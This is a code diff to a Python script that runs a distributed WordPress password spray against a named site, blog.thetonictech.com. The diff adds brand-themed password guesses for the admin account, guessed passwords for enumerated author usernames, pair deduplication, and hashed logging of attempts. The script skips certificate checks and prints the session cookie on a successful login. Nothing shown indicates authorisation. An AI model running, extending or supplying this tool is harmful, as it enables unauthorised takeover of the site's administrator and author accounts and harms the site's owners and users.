@@ -2,7 +2,7 @@
 # Distributed WP password spray for blog.thetonictech.com
 # Usage: wp_spray.py <shard_index 1-based> <total_shards>
 #        wp_spray.py --local <N>
-import sys, re, time, ssl, urllib.request, urllib.parse, urllib.error, http.cookiejar
+import sys, re, time, ssl, hashlib, urllib.request, urllib.parse, urllib.error, http.cookiejar
 
 BASE = "https://blog.thetonictech.com"
 UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36"
@@ -21,6 +21,7 @@ def add(u, pwlist):
 
 # ---- priority 1: admin account 'thetonictech' (full brand set) ----
 add("thetonictech", BRAND)
+add("thetonictech", ["Odogwu@2023","Odogwu@2024","Odogwu@2025","Odogwu@2026","Odogwu@2026!","TheTonicTech@2025","TheTonicTech@2026","Tonictech@2023","Tonictech@2024","Odogwu2024!","Thetonictech@2024"])
 # ---- priority 2: admin via common admin emails ----
 add("admin@thetonictech.com", ["Admin@2026","admin@2026","Password@123","Cardtonic@2024","Cardtonic@2025","TheTonicTech@123"])
 add("thetonictech@thetonictech.com", ["Cardtonic@2024","Cardtonic@2025","Tonictech@2026","TheTonicTech@123","Cardtonic@2026"])
@@ -38,6 +39,9 @@ add("support@thetonictech.com", ["Support@2024","Support@2025","Cardtonic@2024",
 # ---- priority 4: other enumerated author slugs (login may equal nicename) ----
 for s in ["adeniyi","samuel","ann-mbene","glory-pius","b","grandpa","samuel-sunday","kechi-marcus","paulzee","ubani-g","ifybaybeee","vince-notcarter","xyz","5g","blackie","diastema-m","e-s","uchechi-ikpe"]:
     add(s, ["Cardtonic@2024","TheTonicTech@123","Tonictech@2026","Cardtonic@2023","Cardtonic@2025"])
+
+# dedupe preserving order
+_seen=set(); PAIRS=[x for x in PAIRS if not (x in _seen or _seen.add(x))]
 
 CTX = ssl.create_default_context(); CTX.check_hostname=False; CTX.verify_mode=ssl.CERT_NONE
 class NoRedirect(urllib.request.HTTPRedirectHandler):
@@ -125,9 +129,11 @@ def main():
             print(f"{TAG} reached MAX_PER_SHARD={MAX_PER_SHARD}, stopping", flush=True); break
         st, code, sc, extra, html = attempt(op, u, p, form)
         done += 1
-        print(f"{TAG} ATTEMPT n={done} user={u} pwd={p} status={st} code={code} extra={str(extra)[:120]}", flush=True)
+        gidx=PAIRS.index((u,p))
+        pwdh=hashlib.sha1(p.encode()).hexdigest()[:10]
+        print(f"{TAG} ATTEMPT n={done} gidx={gidx} user={u} pwdh={pwdh} status={st} code={code} extra={str(extra)[:120]}", flush=True)
         if st == 'SUCCESS':
-            print(f"{TAG} HIT user={u} pwd={p} cookie={sc}", flush=True); return
+            print(f"{TAG} HIT gidx={PAIRS.index((u,p))} user={u} pwdh={hashlib.sha1(p.encode()).hexdigest()[:10]} cookie={sc}", flush=True); return
         if st in ('RATE','JPBLOCK','GATE'):
             print(f"{TAG} STOP {st} after {done}", flush=True); return
         form = parse_form(html) if html else None
